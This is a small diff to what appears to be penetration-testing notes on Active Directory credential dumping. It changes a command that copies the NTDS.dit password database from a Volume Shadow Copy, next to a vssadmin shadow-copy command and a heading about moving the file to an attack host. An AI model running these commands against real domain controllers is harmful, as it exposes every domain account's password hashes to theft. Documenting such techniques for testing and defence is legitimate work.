@@ -72,7 +72,7 @@ vssadmin CREATE SHADOW /For=C:
 
 #### Copying `NTDS.dit` from the VSS
 ```bash
-cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTDS.dit <DIRECTORY OF NTDS.dit>
+cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\NTDS.dit <DIRECTORY OF NTDS.dit>
 ```
 
 #### Transferring `NTDS.dit` to attack host
